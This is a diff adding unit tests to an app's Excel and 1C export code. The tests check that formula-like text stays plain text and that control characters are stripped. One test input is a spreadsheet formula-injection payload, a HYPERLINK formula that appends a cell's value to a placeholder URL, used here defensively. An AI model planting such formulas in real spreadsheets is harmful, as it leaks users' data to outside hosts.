@@ -3,6 +3,7 @@
 import random
 import string
 import unittest
+import xml.etree.ElementTree as ET
 from datetime import timedelta
 from io import BytesIO
 from unittest.mock import AsyncMock, patch
@@ -11,12 +12,39 @@ import httpx
 from openpyxl import load_workbook
 
 import app.crud.rates as rates
+from pydantic import TypeAdapter
+
 from app.core.database import db_helper
+from app.core.xlsx import xlsx
+from app.crud.onec import OneCExport
+from app.schemas.common import Name, Note
 from app.crud.debts import today
 from app.main import main_app
 from app.tests.db import needs_db, random_ip, random_phone
 
 API = "/api/v1"
+
+
+class ExcelFileTest(unittest.TestCase):
+    def _cells(self, *values):
+        r = xlsx("t", "ru", [("x", "text", "Nomi")], [[v] for v in values])
+        return [row[0] for row in load_workbook(BytesIO(r.body)).active.iter_rows()][1:]
+
+    def test_text_that_looks_like_a_formula_stays_text(self):
+        cell, minus = self._cells('=HYPERLINK("http://x/?"&A1,"ok")', "-5")
+        self.assertEqual(
+            (cell.data_type, cell.value), ("s", '=HYPERLINK("http://x/?"&A1,"ok")')
+        )
+        self.assertEqual((minus.data_type, minus.value), ("s", "-5"))
+
+    def test_control_characters_never_break_a_file(self):
+        # one in a stored name used to fail every Excel file holding it, and 1C's whole file
+        (cell,) = self._cells("Baraka\x0b Market\x00")
+        self.assertEqual(cell.value, "Baraka Market")
+        el = OneCExport._add(ET.Element("x"), "Name", "Baraka\x1b\tMarket")
+        self.assertEqual(el.text, "Baraka\tMarket")
+        self.assertEqual(TypeAdapter(Name).validate_python(" Un\x0c 50 "), "Un 50")
+        self.assertEqual(TypeAdapter(Note).validate_python("a\x07\nb"), "a\nb")
 
 
 @needs_db
